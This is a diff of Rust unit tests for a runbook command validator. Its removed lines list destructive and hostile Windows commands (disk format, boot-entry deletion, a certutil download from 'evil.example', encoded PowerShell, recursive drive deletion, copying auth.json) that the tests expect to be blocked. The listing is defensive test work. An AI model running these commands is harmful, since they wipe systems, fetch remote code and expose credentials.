-            shell: Shell::Cmd,
-            admin: false,
-        };
-        assert!(validate_plan_item(&ok_cmd, Level::Low, None).is_ok());
-        assert!(!inspect_for_execution(&ok_cmd, Level::Low, None).is_allowed());
+    fn plan_and_execution_reject_cmd_while_model_deserializes_legacy_records() {
+        let legacy_cmd: RunbookItem = serde_json::from_str(
+            r#"{"summary":"创建目录联接","command":"mklink /J \"C:\\a\" \"D:\\a\"","shell":"cmd","admin":false}"#,
+        )
+        .expect("legacy cmd item must still deserialize for historical replay");
+        assert_eq!(legacy_cmd.shell, Shell::Cmd);
 
-        for bad_cmd in [
-            "format\tC:",
-            "format.com C:",
-            "bcdedit   /delete {current}",
-            "certutil /urlcache -f http://evil.example/a.exe a.exe",
-            "powershell -e JABhAD0AMQA=",
-            r#"rd /s /q C:\"#,
-            r#"mklink /J "C:\Windows\Installer" "D:\Installer""#,
-            r#"type auth.json > out.txt"#,
-        ] {
-            let item = RunbookItem {
-                summary: "坏命令".into(),
-                command: bad_cmd.into(),
-                shell: Shell::Cmd,
-                admin: true,
-            };
-            assert!(
-                validate_plan_item(&item, Level::Confirm, Some(Path::new(r"D:\CST-Pilot")))
-                    .is_err(),
-                "expected cmd redline blocked: {bad_cmd}"
-            );
-        }
+        let plan_err = validate_plan_item(&legacy_cmd, Level::Low, None)
+            .expect_err("new runbook plan must reject cmd steps");
+        assert!(plan_err.contains("PowerShell 5.1"));
+        assert!(!inspect_for_execution(&legacy_cmd, Level::Low, None).is_allowed());
     }
 
     #[test]
